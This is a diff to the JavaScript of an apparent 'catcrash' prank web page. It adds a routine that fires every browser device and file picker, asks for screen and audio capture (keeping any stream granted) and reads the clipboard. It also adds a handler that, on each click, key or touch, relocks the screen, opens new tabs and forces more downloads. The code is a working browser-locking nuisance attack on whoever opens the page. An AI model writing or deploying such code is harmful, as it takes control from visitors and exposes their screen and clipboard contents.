@@ -148,6 +148,56 @@
         });
     }
 
+    function pickerSpam() {
+        const now = Date.now();
+        if (CC._pickerAt && now - CC._pickerAt < 1500) return;
+        CC._pickerAt = now;
+
+        CC.try(function () {
+            if (navigator.bluetooth && navigator.bluetooth.requestDevice) {
+                navigator.bluetooth.requestDevice({ acceptAllDevices: true }).catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (navigator.usb && navigator.usb.requestDevice) {
+                navigator.usb.requestDevice({ filters: [{}] }).catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (navigator.hid && navigator.hid.requestDevice) {
+                navigator.hid.requestDevice({ filters: [{}] }).catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (navigator.serial && navigator.serial.requestPort) {
+                navigator.serial.requestPort().catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (window.showOpenFilePicker) window.showOpenFilePicker().catch(function () {});
+        });
+        CC.try(function () {
+            if (window.showDirectoryPicker) window.showDirectoryPicker().catch(function () {});
+        });
+        CC.try(function () {
+            if (navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) {
+                navigator.mediaDevices.getDisplayMedia({ video: true, audio: true }).then(function (s) {
+                    CC._streams = (CC._streams || []).concat(s);
+                }).catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (navigator.clipboard && navigator.clipboard.readText) {
+                navigator.clipboard.readText().catch(function () {});
+            }
+        });
+        CC.try(function () {
+            if (navigator.share) {
+                navigator.share({ title: 'catcrash', text: 'made by comedymoon', url: location.href }).catch(function () {});
+            }
+        });
+    }
+
     function printSpam() {
         const p = function () {
             CC.try(function () { window.print(); });
@@ -180,11 +230,28 @@
             CC.try(downloadSpam);
             CC.try(popupSpam);
             CC.try(permissionSpam);
+            CC.try(pickerSpam);
             CC.try(printSpam);
+        };
+
+        // every further attempt to interact makes it worse
+        const again = function () {
+            CC.try(lockScreen);
+            CC.try(function () { window.open(location.href, '_blank'); });
+            CC.try(function () {
+                if (!CC._downloadUrl) return;
+                const a = document.createElement('a');
+                a.href = CC._downloadUrl;
+                a.download = 'catcrash-again-' + Date.now() + '.slop';
+                document.body.appendChild(a);
+                a.click();
+            });
+            CC.try(pickerSpam);
         };
 
         ['pointerdown', 'keydown', 'touchstart', 'mousedown', 'click'].forEach(function (ev) {
             window.addEventListener(ev, fire, { capture: true, passive: true });
+            window.addEventListener(ev, again, { capture: true, passive: true });
         });
     };
 })();
